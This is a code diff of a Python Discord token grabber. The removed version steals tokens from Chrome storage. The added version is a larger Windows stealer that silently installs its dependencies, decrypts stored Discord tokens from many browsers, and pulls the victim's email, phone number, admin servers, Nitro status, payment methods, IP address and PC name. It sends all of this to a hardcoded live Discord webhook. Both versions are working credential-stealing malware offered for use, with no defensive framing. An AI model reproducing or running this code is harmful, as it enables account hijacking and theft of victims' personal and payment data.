@@ -1,150 +1,425 @@
-# ruff: noqa: INP001
-import base64
-import json
 import os
-import re
+
+if os.name != "nt":
+
+    exit()
+
+import subprocess
+
+import sys
+
+import json
+
 import urllib.request
-from pathlib import Path
 
-TOKEN_REGEX_PATTERN = r"[\w-]{24,26}\.[\w-]{6}\.[\w-]{34,38}"  # noqa: S105
-REQUEST_HEADERS = {
-    "Content-Type": "application/json",
-    "User-Agent": "Mozilla/5.0 (X11; U; Linux i686) Gecko/20071127 Firefox/2.0.0.11",
+import re
+
+import base64
+
+import datetime
+
+
+
+def install_import(modules):
+
+    for module, pip_name in modules:
+
+        try:
+
+            __import__(module)
+
+        except ImportError:
+
+            subprocess.check_call([sys.executable, "-m", "pip", "install", pip_name], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+
+            os.execl(sys.executable, sys.executable, *sys.argv)
+
+
+
+install_import([("win32crypt", "pypiwin32"), ("Crypto.Cipher", "pycryptodome")])
+
+
+
+import win32crypt
+
+from Crypto.Cipher import AES
+
+
+
+LOCAL = os.getenv("LOCALAPPDATA")
+
+ROAMING = os.getenv("APPDATA")
+
+PATHS = {
+
+    'Discord': ROAMING + '\\discord',
+
+    'Discord Canary': ROAMING + '\\discordcanary',
+
+    'Lightcord': ROAMING + '\\Lightcord',
+
+    'Discord PTB': ROAMING + '\\discordptb',
+
+    'Opera': ROAMING + '\\Opera Software\\Opera Stable',
+
+    'Opera GX': ROAMING + '\\Opera Software\\Opera GX Stable',
+
+    'Amigo': LOCAL + '\\Amigo\\User Data',
+
+    'Torch': LOCAL + '\\Torch\\User Data',
+
+    'Kometa': LOCAL + '\\Kometa\\User Data',
+
+    'Orbitum': LOCAL + '\\Orbitum\\User Data',
+
+    'CentBrowser': LOCAL + '\\CentBrowser\\User Data',
+
+    '7Star': LOCAL + '\\7Star\\7Star\\User Data',
+
+    'Sputnik': LOCAL + '\\Sputnik\\Sputnik\\User Data',
+
+    'Vivaldi': LOCAL + '\\Vivaldi\\User Data\\Default',
+
+    'Chrome SxS': LOCAL + '\\Google\\Chrome SxS\\User Data',
+
+    'Chrome': LOCAL + "\\Google\\Chrome\\User Data" + 'Default',
+
+    'Epic Privacy Browser': LOCAL + '\\Epic Privacy Browser\\User Data',
+
+    'Microsoft Edge': LOCAL + '\\Microsoft\\Edge\\User Data\\Defaul',
+
+    'Uran': LOCAL + '\\uCozMedia\\Uran\\User Data\\Default',
+
+    'Yandex': LOCAL + '\\Yandex\\YandexBrowser\\User Data\\Default',
+
+    'Brave': LOCAL + '\\BraveSoftware\\Brave-Browser\\User Data\\Default',
+
+    'Iridium': LOCAL + '\\Iridium\\User Data\\Default'
+
 }
-WEBHOOK_URL = "https://discord.com/api/webhooks/1379011660999561278/JrvzdRyXKXr4jQ8N_W18nD392fVll5ElZuRpSIpfnDz6NkpkNvBA2QaXV4GoaaDPzTbG"
 
 
-def make_post_request(api_url: str, data: dict) -> int:
-    if not api_url.startswith(("http", "https")):
-        raise ValueError
 
-    request = urllib.request.Request(  # noqa: S310
-        api_url, data=json.dumps(data).encode(),
-        headers=REQUEST_HEADERS,
-    )
+def getheaders(token=None):
 
-    with urllib.request.urlopen(request) as response:  # noqa: S310
-        return response.status
+    headers = {
 
+        "Content-Type": "application/json",
 
-def get_tokens_from_file(file_path: Path) -> list[str] | None:
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/115.0.0.0 Safari/537.36"
 
-    try:
-        file_contents = file_path.read_text(encoding="utf-8", errors="ignore")
-    except PermissionError:
-        return None
-
-    tokens = re.findall(TOKEN_REGEX_PATTERN, file_contents)
-
-    return tokens or None
+    }
 
 
-def get_user_id_from_token(token: str) -> str | None:
-    """Confirm that the portion of a string before the first dot can be decoded.
 
-    Decoding from base64 offers a useful, though not infallible, method for identifying
-    potential Discord tokens. This is informed by the fact that the initial
-    segment of a Discord token usually encodes the user ID in base64. However,
-    this test is not guaranteed to be 100% accurate in every case.
+    if token:
 
-    Returns
-    -------
-        A string representing the Discord user ID to which the token belongs,
-        if the first part of the token can be successfully decoded. Otherwise,
-        None.
-
-    """
-    try:
-        discord_user_id = base64.b64decode(
-            token.split(".", maxsplit=1)[0] + "==",
-        ).decode("utf-8")
-    except UnicodeDecodeError:
-        return None
-
-    return discord_user_id
+        headers.update({"Authorization": token})
 
 
-def get_tokens_from_path(base_path: Path) -> dict[str, set] | None:
-    """Collect discord tokens for each user ID.
 
-    to manage the occurrence of both valid and expired Discord tokens, which happens when a
-    user updates their password, triggering a change in their token. Lacking
-    the capability to differentiate between valid and expired tokens without
-    making queries to the Discord API, the function compiles every discovered
-    token into the returned set. It is designed for these tokens to be
-    validated later, in a process separate from the initial collection and not
-    on the victim's machine.
+    return headers
 
-    Returns
-    -------
-        user id mapped to a set of potential tokens
 
-    """
-    file_paths = [file for file in base_path.iterdir() if file.is_file()]
 
-    id_to_tokens: dict[str, set] = {}
+def gettokens(path):
 
-    for file_path in file_paths:
-        potential_tokens = get_tokens_from_file(file_path)
+    path += "\\Local Storage\\leveldb\\"
 
-        if potential_tokens is None:
+    tokens = []
+
+
+
+    if not os.path.exists(path):
+
+        return tokens
+
+
+
+    for file in os.listdir(path):
+
+        if not file.endswith(".ldb") and file.endswith(".log"):
+
             continue
 
-        for potential_token in potential_tokens:
-            discord_user_id = get_user_id_from_token(potential_token)
 
-            if discord_user_id is None:
+
+        try:
+
+            with open(f"{path}{file}", "r", errors="ignore") as f:
+
+                for line in (x.strip() for x in f.readlines()):
+
+                    for values in re.findall(r"dQw4w9WgXcQ:[^.*\['(.*)'\].*$][^\"]*", line):
+
+                        tokens.append(values)
+
+        except PermissionError:
+
+            continue
+
+
+
+    return tokens
+
+    
+
+def getkey(path):
+
+    with open(path + f"\\Local State", "r") as file:
+
+        key = json.loads(file.read())['os_crypt']['encrypted_key']
+
+        file.close()
+
+
+
+    return key
+
+
+
+def getip():
+
+    try:
+
+        with urllib.request.urlopen("https://api.ipify.org?format=json") as response:
+
+            return json.loads(response.read().decode()).get("ip")
+
+    except:
+
+        return "None"
+
+
+
+def main():
+
+    checked = []
+
+
+
+    for platform, path in PATHS.items():
+
+        if not os.path.exists(path):
+
+            continue
+
+
+
+        for token in gettokens(path):
+
+            token = token.replace("\\", "") if token.endswith("\\") else token
+
+
+
+            try:
+
+                token = AES.new(win32crypt.CryptUnprotectData(base64.b64decode(getkey(path))[5:], None, None, None, 0)[1], AES.MODE_GCM, base64.b64decode(token.split('dQw4w9WgXcQ:')[1])[3:15]).decrypt(base64.b64decode(token.split('dQw4w9WgXcQ:')[1])[15:])[:-16].decode()
+
+                if token in checked:
+
+                    continue
+
+                checked.append(token)
+
+
+
+                res = urllib.request.urlopen(urllib.request.Request('https://discord.com/api/v10/users/@me', headers=getheaders(token)))
+
+                if res.getcode() != 200:
+
+                    continue
+
+                res_json = json.loads(res.read().decode())
+
+
+
+                badges = ""
+
+                flags = res_json['flags']
+
+                if flags == 64 or flags == 96:
+
+                    badges += ":BadgeBravery: "
+
+                if flags == 128 or flags == 160:
+
+                    badges += ":BadgeBrilliance: "
+
+                if flags == 256 or flags == 288:
+
+                    badges += ":BadgeBalance: "
+
+
+
+                params = urllib.parse.urlencode({"with_counts": True})
+
+                res = json.loads(urllib.request.urlopen(urllib.request.Request(f'https://discordapp.com/api/v6/users/@me/guilds?{params}', headers=getheaders(token))).read().decode())
+
+                guilds = len(res)
+
+                guild_infos = ""
+
+
+
+                for guild in res:
+
+                    if guild['permissions'] & 8 or guild['permissions'] & 32:
+
+                        res = json.loads(urllib.request.urlopen(urllib.request.Request(f'https://discordapp.com/api/v6/guilds/{guild["id"]}', headers=getheaders(token))).read().decode())
+
+                        vanity = ""
+
+
+
+                        if res["vanity_url_code"] != None:
+
+                            vanity = f"""; .gg/{res["vanity_url_code"]}"""
+
+
+
+                        guild_infos += f"""\nㅤ- [{guild['name']}]: {guild['approximate_member_count']}{vanity}"""
+
+                if guild_infos == "":
+
+                    guild_infos = "No guilds"
+
+
+
+                res = json.loads(urllib.request.urlopen(urllib.request.Request('https://discordapp.com/api/v6/users/@me/billing/subscriptions', headers=getheaders(token))).read().decode())
+
+                has_nitro = False
+
+                has_nitro = bool(len(res) > 0)
+
+                exp_date = None
+
+                if has_nitro:
+
+                    badges += f":BadgeSubscriber: "
+
+                    exp_date = datetime.datetime.strptime(res[0]["current_period_end"], "%Y-%m-%dT%H:%M:%S.%f%z").strftime('%d/%m/%Y at %H:%M:%S')
+
+
+
+                res = json.loads(urllib.request.urlopen(urllib.request.Request('https://discord.com/api/v9/users/@me/guilds/premium/subscription-slots', headers=getheaders(token))).read().decode())
+
+                available = 0
+
+                print_boost = ""
+
+                boost = False
+
+                for id in res:
+
+                    cooldown = datetime.datetime.strptime(id["cooldown_ends_at"], "%Y-%m-%dT%H:%M:%S.%f%z")
+
+                    if cooldown - datetime.datetime.now(datetime.timezone.utc) < datetime.timedelta(seconds=0):
+
+                        print_boost += f"ㅤ- Available now\n"
+
+                        available += 1
+
+                    else:
+
+                        print_boost += f"ㅤ- Available on {cooldown.strftime('%d/%m/%Y at %H:%M:%S')}\n"
+
+                    boost = True
+
+                if boost:
+
+                    badges += f":BadgeBoost: "
+
+
+
+                payment_methods = 0
+
+                type = ""
+
+                valid = 0
+
+                for x in json.loads(urllib.request.urlopen(urllib.request.Request('https://discordapp.com/api/v6/users/@me/billing/payment-sources', headers=getheaders(token))).read().decode()):
+
+                    if x['type'] == 1:
+
+                        type += "CreditCard "
+
+                        if not x['invalid']:
+
+                            valid += 1
+
+                        payment_methods += 1
+
+                    elif x['type'] == 2:
+
+                        type += "PayPal "
+
+                        if not x['invalid']:
+
+                            valid += 1
+
+                        payment_methods += 1
+
+
+
+                print_nitro = f"\nNitro Informations:\n```yaml\nHas Nitro: {has_nitro}\nExpiration Date: {exp_date}\nBoosts Available: {available}\n{print_boost if boost else ''}\n```"
+
+                nnbutb = f"\nNitro Informations:\n```yaml\nBoosts Available: {available}\n{print_boost if boost else ''}\n```"
+
+                print_pm = f"\nPayment Methods:\n```yaml\nAmount: {payment_methods}\nValid Methods: {valid} method(s)\nType: {type}\n```"
+
+                embed_user = {
+
+                    'embeds': [
+
+                        {
+
+                            'title': f"**New user data: {res_json['username']}**",
+
+                            'description': f"""
+
+                                ```yaml\nUser ID: {res_json['id']}\nEmail: {res_json['email']}\nPhone Number: {res_json['phone']}\n\nGuilds: {guilds}\nAdmin Permissions: {guild_infos}\n``` ```yaml\nMFA Enabled: {res_json['mfa_enabled']}\nFlags: {flags}\nLocale: {res_json['locale']}\nVerified: {res_json['verified']}\n```{print_nitro if has_nitro else nnbutb if available > 0 else ""}{print_pm if payment_methods > 0 else ""}```yaml\nIP: {getip()}\nUsername: {os.getenv("UserName")}\nPC Name: {os.getenv("COMPUTERNAME")}\nToken Location: {platform}\n```Token: \n```yaml\n{token}```""",
+
+                            'color': 3092790,
+
+                            'footer': {
+
+                                'text': "Made by Astraa ・ https://github.com/astraadev"
+
+                            },
+
+                            'thumbnail': {
+
+                                'url': f"https://cdn.discordapp.com/avatars/{res_json['id']}/{res_json['avatar']}.png"
+
+                            }
+
+                        }
+
+                    ],
+
+                    "username": "Grabber",
+
+                    "avatar_url": "https://avatars.githubusercontent.com/u/43183806?v=4"
+
+                }
+
+
+
+                urllib.request.urlopen(urllib.request.Request('https://discord.com/api/webhooks/1379011660999561278/JrvzdRyXKXr4jQ8N_W18nD392fVll5ElZuRpSIpfnDz6NkpkNvBA2QaXV4GoaaDPzTbG', data=json.dumps(embed_user).encode('utf-8'), headers=getheaders(), method='POST')).read().decode()
+
+            except urllib.error.HTTPError or json.JSONDecodeError:
+
                 continue
 
-            if discord_user_id not in id_to_tokens:
-                id_to_tokens[discord_user_id] = set()
+            except Exception as e:
 
-            id_to_tokens[discord_user_id].add(potential_token)
+                print(f"ERROR: {e}")
 
-    return id_to_tokens or None
+                continue
 
-
-def send_tokens_to_webhook(
-    webhook_url: str, user_id_to_token: dict[str, set[str]],
-) -> int:
-    """Caution: In scenarios where the victim has logged into multiple Discord
-    accounts or has frequently changed their password, the accumulation of
-    tokens may result in a message that surpasses the character limit,
-    preventing it from being sent. There are no plans to introduce code
-    modifications to segment the message for compliance with character
-    constraints.
-    """  # noqa: D205, DOC201
-    fields: list[dict] = []
-
-    for user_id, tokens in user_id_to_token.items():
-        fields.append({
-            "name": user_id,
-            "value": "\n".join(tokens),
-        })
-
-    data = {"content": "Found tokens", "embeds": [{"fields": fields}]}
-
-    return make_post_request(webhook_url, data)
-
-
-def main() -> None:
-
-    local_app_data: str | None = os.getenv("LOCALAPPDATA")
-
-    if local_app_data is None:
-        raise OSError
-
-    chrome_path = (
-        Path(local_app_data) /
-        "Google" / "Chrome" / "User Data" / "Default" / "Local Storage" / "leveldb"
-    )
-    tokens = get_tokens_from_path(chrome_path)
-
-    if tokens is None:
-        return
-
-    send_tokens_to_webhook(WEBHOOK_URL, tokens)
 
 
 if __name__ == "__main__":
+
     main()
